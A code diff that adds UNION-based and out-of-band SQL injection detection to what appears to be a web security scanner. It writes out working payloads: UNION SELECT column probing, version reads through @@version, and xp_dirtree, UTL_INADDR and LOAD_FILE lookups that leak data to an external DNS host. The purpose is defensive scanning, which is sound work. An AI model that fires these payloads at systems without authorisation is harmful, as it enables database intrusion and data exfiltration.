@@ -15,7 +15,7 @@ from html.parser import HTMLParser
 
 from ..http import Response
 from ..models import Finding
-from .analysis import Verdict, _view, boolean_oracle, time_oracle, token
+from .analysis import Verdict, _view, boolean_oracle, clean, time_oracle, token
 from .base import Check, ScanContext, register
 from .errors import evaluated_identifier, new_error
 from .insertion import Point, PointCheck, baseline, describe, point_finding, send
@@ -38,13 +38,19 @@ class SqlInjectionCheck(PointCheck):
     name = "sqli"
     bug_class = "injection.sql"
     risk = "active"
-    description = "SQL injection: database errors, true/false conditions, conditional errors and time delays, in every request part"
+    description = "SQL injection: database errors, true/false conditions, conditional errors, UNION reads, time delays and out-of-band callbacks, in every request part"
 
     def probe(self, ctx: ScanContext, point: Point) -> Finding | None:
         base = baseline(ctx, point)
         if base.status == 0:
             return None
-        return self._errors(ctx, point, base) or self._boolean(ctx, point, base) or self._timed(ctx, point)
+        return (
+            self._errors(ctx, point, base)
+            or self._union(ctx, point, base)
+            or self._boolean(ctx, point, base)
+            or self._timed(ctx, point)
+            or self._oob(ctx, point)
+        )
 
     def _errors(self, ctx: ScanContext, point: Point, base: Response) -> Finding | None:
         for suffix, repaired in (("'", "''"), ('"', '""'), ("\\", "\\\\"), ("')", None)):
@@ -133,6 +139,100 @@ class SqlInjectionCheck(PointCheck):
                 return self._finding(
                     point, f"Blind SQL injection (time-based, {product})", "confirmed", verdict.evidence(), "time-based",
                     f"The database paused for as long as {point.label} asked: {verdict.detail}. Payload: {describe(verdict.true_value)}.",
+                )
+        return None
+
+    def _union(self, ctx: ScanContext, point: Point, base: Response) -> Finding | None:
+        """UNION SELECT reads attacker-chosen data into the page. Proof: a random marker that the
+        database returns, found in a place that is not just our payload echoed back."""
+        if ctx.quick:
+            return None
+        value = point.value
+        if value not in base.body and not ctx.deep:
+            return None  # the page does not show this value, so UNION data would not surface here either
+        contexts: list[tuple[str, str]] = []
+        if re.fullmatch(r"-?\d+", value):
+            contexts.append(("number", value))
+        for q in ("'", '"'):
+            contexts.append((f"{q}-quoted", value + q))
+        mark = token("un")
+        for label, prefix in contexts:
+            columns = self._union_columns(ctx, point, base, prefix)
+            if not columns:
+                continue
+            count, comment = columns
+            for pos in range(count):
+                cols = ["NULL"] * count
+                cols[pos] = f"'{mark}'"
+                payload = f"{prefix} UNION SELECT {','.join(cols)} {comment}".rstrip()
+                resp = send(ctx, point, payload)
+                if resp.status == 0 or new_error("sql", resp.body, base.body)[0]:
+                    continue
+                if mark not in clean(resp.body, payload).lower():
+                    continue  # the marker is only our echoed payload, not a value the database returned
+                evidence = [base.evidence("original value"), resp.evidence(f"marker returned by the database: {payload}")]
+                version = self._union_version(ctx, point, prefix, count, pos, comment, evidence)
+                extra = f" The database even returned its version string: {version[:120]}." if version else ""
+                return self._finding(
+                    point, "SQL injection (UNION-based)", "confirmed", evidence, "union-based",
+                    f"A UNION SELECT appended to {point.label} ({label} context, {count} columns) put attacker-chosen "
+                    f"data into the page: the random marker {describe(mark)} came back from the database.{extra}",
+                )
+        return None
+
+    def _union_columns(self, ctx: ScanContext, point: Point, base: Response, prefix: str) -> tuple[int, str] | None:
+        """Number of columns the query selects, and the comment style that worked. None when UNION does not parse."""
+        broken = send(ctx, point, prefix)
+        broken_errored = bool(new_error("sql", broken.body, base.body)[0]) or broken.status >= 500
+        for count in range(1, 11):
+            nulls = ",".join(["NULL"] * count)
+            for comment in ("-- -", "#", "-- "):
+                resp = send(ctx, point, f"{prefix} UNION SELECT {nulls} {comment}".rstrip())
+                if not resp.status or resp.status >= 500 or new_error("sql", resp.body, base.body)[0]:
+                    continue
+                # The lone-quote form must behave differently, so we know the value really reaches the query
+                # rather than every input returning the same page.
+                if broken_errored or _view(resp) != _view(broken):
+                    return count, comment
+        return None
+
+    def _union_version(self, ctx: ScanContext, point: Point, prefix: str, count: int, pos: int, comment: str, evidence: list) -> str:
+        for expr in ("@@version", "version()", "sqlite_version()"):
+            cols = ["NULL"] * count
+            cols[pos] = expr
+            payload = f"{prefix} UNION SELECT {','.join(cols)} {comment}".rstrip()
+            resp = send(ctx, point, payload)
+            shown = clean(resp.body, payload)
+            found = re.search(r"\b\d+\.\d[\w.\-]*\b", shown)
+            if found and not new_error("sql", resp.body, "")[0]:
+                evidence.append(resp.evidence(f"database version read with {expr}"))
+                return found.group(0)
+        return ""
+
+    def _oob(self, ctx: ScanContext, point: Point) -> Finding | None:
+        """Out-of-band SQL injection: the database is made to look up a name we control. Proof: the callback arrives."""
+        if ctx.quick or not ctx.guard.allows("network"):
+            return None
+        listener = listener_for(ctx)
+        if listener is None or not listener.ticket().dns_name:
+            return None
+        v = point.value
+        for product, builder in (
+            ("Microsoft SQL Server", lambda host: f"{v}';EXEC master..xp_dirtree '\\\\{host}\\x';--"),
+            ("Oracle", lambda host: f"{v}'||(SELECT UTL_INADDR.GET_HOST_ADDRESS('{host}') FROM dual)||'"),
+            ("MySQL/MariaDB", lambda host: f"{v}' AND (SELECT LOAD_FILE(CONCAT('\\\\\\\\',(SELECT @@version),'.{host}\\\\x')))-- -"),
+        ):
+            if product == "Microsoft SQL Server" and point.ep.method not in ("GET", "HEAD"):
+                continue  # the stacked statement is only clearly harmless for a read
+            ticket = listener.ticket(product)
+            send(ctx, point, builder(ticket.dns_name))
+            hits = listener.wait(ticket, seconds=3.0)
+            if hits:
+                return self._finding(
+                    point, f"Out-of-band SQL injection ({product})", "confirmed",
+                    [{"notes": f"the database looked up a name we control: {hits[0]}"}], "out-of-band",
+                    f"A payload in {point.label} made the database contact a server we control ({product}). "
+                    "This proves code runs inside the database even though the page shows nothing.",
                 )
         return None
 
